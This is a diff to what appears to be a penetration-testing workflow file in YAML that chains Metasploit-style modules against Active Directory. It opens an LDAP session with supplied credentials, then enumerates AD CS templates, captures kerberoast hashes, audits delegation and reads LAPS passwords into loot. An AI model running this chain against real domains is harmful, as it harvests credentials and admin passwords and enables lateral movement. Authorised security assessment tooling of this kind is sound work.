@@ -21,6 +21,8 @@ variables:
   domain:
     description: AD DNS domain for GPP/SMB checks (e.g. corp.local)
     default: ""
+  ldap_port: "389"
+  ldap_session_id: ""
 start_step: password_policy
 steps:
   password_policy:
@@ -149,5 +151,55 @@ steps:
       domain: "${domain}"
       username: "${username}"
       password: "${password}"
+    on_success: ldap_bind
+    on_failure: ldap_bind
+  ldap_bind:
+    module: auxiliary/admin/ldap/ldap_bind_session_launcher
+    description: Open LDAP post-exploitation session with workflow credentials
+    options:
+      target: "${target}"
+      username: "${username}"
+      password: "${password}"
+      port: "${ldap_port}"
+    output_mapping:
+      ldap_session_id: ldap_session_id
+    on_success: adcs_post
+    on_failure: adcs_post
+  adcs_post:
+    module: post/ldap/gather/adcs_templates
+    description: AD CS templates / ESC hints (LDAP session)
+    input_mapping:
+      ldap_session_id: session_id
+    options:
+      session_id: "${ldap_session_id}"
+      export_json: loot/adcs_templates.json
+    on_success: kerberoast_post
+    on_failure: kerberoast_post
+  kerberoast_post:
+    module: post/ldap/gather/kerberoast
+    description: Native kerberoast hash capture
+    input_mapping:
+      ldap_session_id: session_id
+    options:
+      session_id: "${ldap_session_id}"
+      request_hashes: "true"
+    on_success: delegation_post
+    on_failure: delegation_post
+  delegation_post:
+    module: post/ldap/gather/delegation_audit
+    description: Unconstrained / constrained / RBCD audit
+    input_mapping:
+      ldap_session_id: session_id
+    options:
+      session_id: "${ldap_session_id}"
+    on_success: laps_post
+    on_failure: laps_post
+  laps_post:
+    module: post/ldap/gather/laps_passwords
+    description: LAPS passwords readable to bind user
+    input_mapping:
+      ldap_session_id: session_id
+    options:
+      session_id: "${ldap_session_id}"
     on_success: null
     on_failure: null
